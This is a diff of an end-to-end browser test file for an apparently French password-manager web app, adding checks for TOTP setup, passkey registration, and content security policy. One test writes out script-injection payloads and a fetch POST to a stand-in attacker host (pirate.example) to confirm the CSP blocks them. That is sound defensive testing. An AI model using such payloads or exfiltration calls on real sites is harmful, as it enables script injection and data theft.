@@ -44,6 +44,10 @@ before(async () => {
     page = await browser.newPage();
     page.setDefaultTimeout(10000);
     page.on('pageerror', error => errors.push(error.message));
+    // Une page bloquée par notre propre CSP, ou une expression Alpine refusée, est une panne.
+    page.on('console', message => {
+        if (/Content Security Policy|Content-Security-Policy|Alpine|CSP/.test(message.text())) errors.push(`${page.url()} ${message.text()}`);
+    });
     await page.route('**/*', route => {
         const url = new URL(route.request().url());
         if (url.origin !== origin) return route.abort();
@@ -119,7 +123,7 @@ test('real registration, email verification and every vault form type', async ()
 });
 
 test('real generator, settings and trash pages render without script errors', async () => {
-    for (const path of ['/generateur', '/settings', '/settings/sessions', '/partage', '/corbeille', '/dashboard']) {
+    for (const path of ['/pricing', '/privacy', '/services/creer', '/generateur', '/settings', '/settings/sessions', '/partage', '/corbeille', '/dashboard']) {
         const response = await page.goto(origin + path);
         assert.equal(response.status(), 200, path);
         await page.waitForTimeout(100);
@@ -146,13 +150,62 @@ test('real generator, settings and trash pages render without script errors', as
     assert.deepEqual(errors, []);
 });
 
+test('TOTP setup asks for the master password and draws the QR code', async () => {
+    await page.goto(origin + '/settings');
+    await page.getByRole('button', { name: 'Configurer', exact: true }).click();
+    await page.locator('#modal-master-champ').fill(master);
+    await page.locator('#modal-master button[type=submit]').click();
+    await page.locator('code').filter({ hasText: /^[A-Z2-7]{32}$/ }).waitFor();
+    assert.deepEqual(errors, []);
+});
+
+test('attack: script injected in a page cannot run nor send data out', async () => {
+    await page.goto(origin + '/dashboard');
+    const before = errors.length;
+    const result = await page.evaluate(async () => {
+        const blocked = [];
+        document.addEventListener('securitypolicyviolation', event => blocked.push(event.effectiveDirective));
+        const holder = document.createElement('div');
+        holder.innerHTML = '<img src="data:image/gif;base64,x" onerror="window.pirate=1"><a href="javascript:window.pirate=2">x</a>';
+        document.body.append(holder);
+        const inline = document.createElement('script');
+        inline.textContent = 'window.pirate=3';
+        document.body.append(inline);
+        const remote = document.createElement('script');
+        remote.src = 'https://pirate.example/x.js';
+        document.body.append(remote);
+        holder.querySelector('a').click();
+        let evalBlocked = false;
+        // Hors de l'appel de Playwright, qui lève lui-même l'interdiction d'eval.
+        await new Promise(resolve => setTimeout(() => {
+            try { (0, eval)('window.pirate=4'); } catch { evalBlocked = true; }
+            resolve();
+        }, 50));
+        const sent = await fetch('https://pirate.example/vol', { method: 'POST', body: 'x', mode: 'no-cors' }).then(() => true, () => false);
+        await new Promise(resolve => setTimeout(resolve, 300));
+        return { pirate: window.pirate ?? null, evalBlocked, sent, blocked: [...new Set(blocked)].sort() };
+    });
+    errors.length = before;
+    assert.equal(result.pirate, null);
+    assert.equal(result.evalBlocked, true);
+    assert.equal(result.sent, false);
+    assert.ok(result.blocked.includes('connect-src'), 'The browser itself must refuse to send data to another site');
+    assert.ok(result.blocked.some(directive => directive.startsWith('script-src')));
+});
+
 test('real WebAuthn registration, logout, assertion and vault unlock', async () => {
     await page.goto(origin + '/settings');
     const cdp = await page.context().newCDPSession(page);
     await cdp.send('WebAuthn.enable');
     await cdp.send('WebAuthn.addVirtualAuthenticator', { options: { protocol: 'ctap2', transport: 'internal', hasResidentKey: true, hasUserVerification: true, isUserVerified: true, automaticPresenceSimulation: true } });
     const registration = page.waitForResponse(response => response.url().endsWith('/passkeys/inscrire'));
-    await page.evaluate(() => window.inscrirePasskey('Browser virtual authenticator'));
+    await page.locator('[data-passkey-register]').click();
+    await page.locator('#modal-master-champ').fill('Not-The-Master-2026!');
+    await page.locator('#modal-master button[type=submit]').click();
+    await page.locator('.toast-message').filter({ hasText: 'Master password incorrect' }).waitFor();
+    await page.locator('[data-passkey-register]').click();
+    await page.locator('#modal-master-champ').fill(master);
+    await page.locator('#modal-master button[type=submit]').click();
     const response = await registration;
     assert.equal(response.status(), 200, await response.text());
     assert.equal((await response.json()).success, true);
@@ -162,7 +215,7 @@ test('real WebAuthn registration, logout, assertion and vault unlock', async () 
     await page.locator('form[action$="/deconnexion"] button').first().click();
     await page.waitForURL('**/connexion');
     const assertion = page.waitForResponse(response => response.url().endsWith('/passkeys/connecter'));
-    await page.evaluate(() => window.connecterAvecPasskey());
+    await page.locator('[data-passkey-login]').click();
     const loggedIn = await assertion;
     assert.equal(loggedIn.status(), 200, await loggedIn.text());
     // Une passkey remplace le mot de passe du compte, jamais le master password.
@@ -187,6 +240,21 @@ test('mobile navigation opens, closes and reaches the vault', async () => {
     await page.locator('.sidebar a[href$="/dashboard"]').click();
     await page.waitForURL('**/dashboard');
     assert.deepEqual(errors, []);
+});
+
+test('public and error pages respect the content security policy', async () => {
+    const context = await browser.newContext();
+    const guest = await context.newPage();
+    const problems = [];
+    guest.on('pageerror', error => problems.push(error.message));
+    guest.on('console', message => { if (/Content.Security.Policy|Alpine|CSP/.test(message.text())) problems.push(`${guest.url()} ${message.text()}`); });
+    await guest.route('**/*', route => new URL(route.request().url()).origin === origin ? route.continue() : route.abort());
+    for (const path of ['/', '/pricing', '/privacy', '/connexion', '/inscription', '/page-absente']) {
+        await guest.goto(origin + path);
+        await guest.waitForTimeout(150);
+    }
+    await context.close();
+    assert.deepEqual(problems, []);
 });
 
 test('admin grants and revokes complimentary access, confirms deletion, and enforces CSRF', async () => {
@@ -245,7 +313,7 @@ test('complimentary owner can create a family and the admin user table remains u
     await selfRow.getByRole('button', { name: 'Offrir le forfait Famille', exact: true }).click();
     await selfRow.getByText('Famille offert', { exact: true }).waitFor();
     await page.goto(origin + '/famille');
-    await page.getByRole('button', { name: /^Coffre famille/ }).click();
+    await page.getByRole('tab', { name: /^Coffre famille/ }).click();
     const created = page.waitForResponse(response => response.url().endsWith('/famille/creer'));
     await page.locator('button:visible', { hasText: 'Créer mon groupe →' }).click();
     assert.equal((await created).status(), 201);
